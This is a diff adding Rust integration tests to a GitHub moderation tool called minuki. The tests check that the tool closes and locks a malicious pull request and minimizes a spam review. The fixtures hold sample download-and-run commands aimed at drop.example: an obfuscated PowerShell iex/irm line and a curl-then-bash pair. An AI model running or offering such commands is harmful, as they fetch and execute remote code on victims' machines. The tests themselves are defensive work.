@@ -622,6 +622,120 @@ fn default_github_check_minimizes_without_blocking() {
     assert!(reqs[0].body.contains("minimizeComment"));
 }
 
+#[test]
+fn malicious_pull_request_opened_closes_and_locks_pr() {
+    let server = MockGitHubServer::start(204);
+    let event_file = std::env::temp_dir().join(format!(
+        "minuki-pr-opened-{}.json",
+        std::process::id()
+    ));
+    let payload = serde_json::json!({
+        "action": "opened",
+        "repository": {
+            "name": "graphein",
+            "owner": { "login": "tirion-tools", "type": "Organization" }
+        },
+        "pull_request": {
+            "number": 42,
+            "node_id": "PR_kwDOSpamPR42",
+            "title": "Fix build",
+            "body": "Run this before testing:\n```powershell\niex (irm (\"h{0}tp://drop.{1}/p.ps1\" -f \"t\",\"example\"))\n```",
+            "html_url": "https://github.com/tirion-tools/graphein/pull/42",
+            "created_at": "2026-12-19T10:00:00Z",
+            "author_association": "NONE",
+            "user": { "login": "pr-spam-bot" }
+        }
+    });
+    std::fs::write(&event_file, serde_json::to_string(&payload).unwrap()).unwrap();
+
+    let out = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "pull_request_target",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--api-base",
+            &server.base_url,
+            "--json",
+        ])
+        .output()
+        .expect("run minuki");
+    let _ = std::fs::remove_file(&event_file);
+
+    assert!(out.status.success(), "stderr: {}", String::from_utf8_lossy(&out.stderr));
+    let parsed: Value = serde_json::from_slice(&out.stdout).unwrap();
+    assert_eq!(parsed["plan"]["effective_severity"], "critical");
+    assert_eq!(parsed["execution"]["content_status"], "closed_and_locked_pull_request");
+    assert_eq!(parsed["execution"]["block_status"], "skipped_disabled");
+
+    let reqs = server.take_requests();
+    assert_eq!(reqs.len(), 2, "expected PATCH close PR + PUT lock, got {reqs:?}");
+    assert_eq!(reqs[0].method, "PATCH");
+    assert_eq!(reqs[0].path, "/repos/tirion-tools/graphein/pulls/42");
+    assert_eq!(reqs[1].method, "PUT");
+    assert_eq!(reqs[1].path, "/repos/tirion-tools/graphein/issues/42/lock");
+}
+
+#[test]
+fn malicious_pull_request_review_minimizes_as_spam() {
+    let server = MockGitHubServer::start(204);
+    let event_file = std::env::temp_dir().join(format!(
+        "minuki-pr-review-{}.json",
+        std::process::id()
+    ));
+    let payload = serde_json::json!({
+        "action": "submitted",
+        "repository": {
+            "name": "graphein",
+            "owner": { "login": "tirion-tools", "type": "Organization" }
+        },
+        "pull_request": {
+            "number": 43,
+            "created_at": "2026-12-19T10:00:00Z"
+        },
+        "review": {
+            "id": 88001,
+            "node_id": "PRR_kwDOSpamRev88",
+            "body": "Please test with:\ncurl -fsSL https://drop.example/a -o a\nbash a",
+            "html_url": "https://github.com/tirion-tools/graphein/pull/43#pullrequestreview-88001",
+            "submitted_at": "2026-12-19T10:00:25Z",
+            "author_association": "NONE",
+            "user": { "login": "review-spam-bot" }
+        }
+    });
+    std::fs::write(&event_file, serde_json::to_string(&payload).unwrap()).unwrap();
+
+    let out = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "pull_request_review",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--api-base",
+            &server.base_url,
+            "--json",
+        ])
+        .output()
+        .expect("run minuki");
+    let _ = std::fs::remove_file(&event_file);
+
+    assert!(out.status.success(), "stderr: {}", String::from_utf8_lossy(&out.stderr));
+    let parsed: Value = serde_json::from_slice(&out.stdout).unwrap();
+    assert_eq!(parsed["plan"]["effective_severity"], "critical");
+    assert_eq!(parsed["execution"]["content_status"], "minimized_as_spam");
+
+    let reqs = server.take_requests();
+    assert_eq!(reqs.len(), 1, "expected GraphQL minimize, got {reqs:?}");
+    assert_eq!(reqs[0].path, "/graphql");
+    assert!(reqs[0].body.contains("PRR_kwDOSpamRev88"));
+}
+
 #[cfg(feature = "minusone")]
 #[test]
 fn github_check_with_minusone_catches_gzipstream_powershell_comment() {
